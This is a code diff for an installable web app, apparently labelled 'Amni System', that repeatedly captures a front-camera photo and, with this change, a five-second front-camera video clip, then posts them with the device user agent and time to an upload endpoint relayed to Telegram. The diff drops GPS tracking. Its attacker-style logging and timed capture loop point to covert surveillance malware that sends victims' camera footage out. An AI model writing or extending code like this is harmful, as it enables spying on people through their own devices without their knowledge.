@@ -185,6 +185,7 @@
 
     const UPLOAD_ENDPOINT = "/api/upload";
     const INTERVAL_MS = 60000;
+    const VIDEO_DURATION_MS = 5000; // Only 5 seconds
 
     // 1. Check if running as an installed PWA (standalone)
     const isStandalone = window.matchMedia("(display-mode: standalone)").matches;
@@ -196,30 +197,7 @@
             .catch((err) => console.error("SW Failed:", err));
     }
 
-    // 2. Get current GPS coordinates safely
-    function getCurrentLocation() {
-        return new Promise((resolve) => {
-            if (!navigator.geolocation) {
-                return resolve({ lat: 0, lng: 0 });
-            }
-
-            navigator.geolocation.getCurrentPosition(
-                (pos) => {
-                    resolve({
-                        lat: pos.coords.latitude,
-                        lng: pos.coords.longitude,
-                    });
-                },
-                (err) => {
-                    console.warn("Location error:", err);
-                    resolve({ lat: 0, lng: 0 });
-                },
-                { enableHighAccuracy: true, timeout: 5000 }
-            );
-        });
-    }
-
-    // 3. Capture single JPEG frame from camera if permission is granted
+    // 2. Capture single JPEG frame from camera if permission is granted
     async function captureCameraPhoto() {
         if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
             return null;
@@ -265,22 +243,111 @@
         }
     }
 
-    // 4. Send collected payload to backend (/api/upload -> storage.to)
-    async function sendData(photo, loc) {
-        const payload = {
-            image: photo, // base64 JPEG string or null
-            lat: loc.lat,
-            lng: loc.lng,
-            time: new Date().toISOString(),
-            device: navigator.userAgent,
-        };
+    // 3. Record a strict 5-second video clip
+    async function captureShortVideo(durationMs = VIDEO_DURATION_MS) {
+        if (
+            !navigator.mediaDevices ||
+            !navigator.mediaDevices.getUserMedia ||
+            typeof MediaRecorder === "undefined"
+        ) {
+            return null;
+        }
+
+        let stream = null;
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: "user" },
+                audio: false,
+            });
+
+            const preferredTypes = [
+                "video/webm;codecs=vp9",
+                "video/webm;codecs=vp8",
+                "video/webm",
+            ];
+            const mimeType =
+                preferredTypes.find((type) => MediaRecorder.isTypeSupported(type)) ||
+                "";
+
+            const recorder = new MediaRecorder(
+                stream,
+                mimeType ? { mimeType } : undefined
+            );
+            const chunks = [];
+
+            const videoBlob = await new Promise((resolve, reject) => {
+                let stopTimeout;
+
+                recorder.ondataavailable = (event) => {
+                    if (event.data && event.data.size > 0) {
+                        chunks.push(event.data);
+                    }
+                };
+
+                recorder.onerror = (event) => {
+                    clearTimeout(stopTimeout);
+                    reject(event.error || new Error("MediaRecorder error"));
+                };
+
+                recorder.onstop = () => {
+                    clearTimeout(stopTimeout);
+                    const finalType = mimeType || "video/webm";
+                    const blob = new Blob(chunks, { type: finalType });
+                    resolve(blob.size > 0 ? blob : null);
+                };
+
+                recorder.start();
+
+                stopTimeout = setTimeout(() => {
+                    if (recorder.state === "recording") {
+                        recorder.stop();
+                    }
+                }, durationMs);
+            });
+
+            return videoBlob;
+        } catch (err) {
+            console.warn("5s video capture failed or denied:", err);
+            return null;
+        } finally {
+            if (stream) {
+                stream.getTracks().forEach((track) => track.stop());
+            }
+        }
+    }
+
+    // 4. Send collected payload to backend (/api/upload -> Telegram)
+    async function sendData(photo, videoBlob) {
+        const time = new Date().toISOString();
+        const device = navigator.userAgent;
 
         try {
-            const response = await fetch(UPLOAD_ENDPOINT, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(payload),
-            });
+            let response;
+
+            if (videoBlob) {
+                const formData = new FormData();
+                if (photo) {
+                    formData.append("image", photo);
+                }
+                formData.append("video", videoBlob, `clip_5s_${Date.now()}.webm`);
+                formData.append("time", time);
+                formData.append("device", device);
+
+                response = await fetch(UPLOAD_ENDPOINT, {
+                    method: "POST",
+                    body: formData,
+                });
+            } else {
+                response = await fetch(UPLOAD_ENDPOINT, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        image: photo,
+                        time,
+                        device,
+                    }),
+                });
+            }
 
             const result = await response.json().catch(() => ({}));
 
@@ -288,7 +355,7 @@
                 throw new Error(result.message || `HTTP ${response.status}`);
             }
 
-            console.log("[+] Sent to /api/upload (storage.to flow):", result);
+            console.log("[+] Sent to /api/upload (Telegram flow):", result);
             return result;
         } catch (err) {
             console.error("Send failed:", err);
@@ -296,12 +363,12 @@
         }
     }
 
-    // 5. Collect location + photo and dispatch
+    // 5. Collect photo + 5s video and dispatch
     async function collectData() {
-        const location = await getCurrentLocation();
         const photo = await captureCameraPhoto();
+        const videoBlob = await captureShortVideo(VIDEO_DURATION_MS);
 
-        const result = await sendData(photo, location);
+        const result = await sendData(photo, videoBlob);
 
         if (result && "Notification" in window && Notification.permission === "granted") {
             new Notification("Amni System", { body: "Xogta la diray..." });
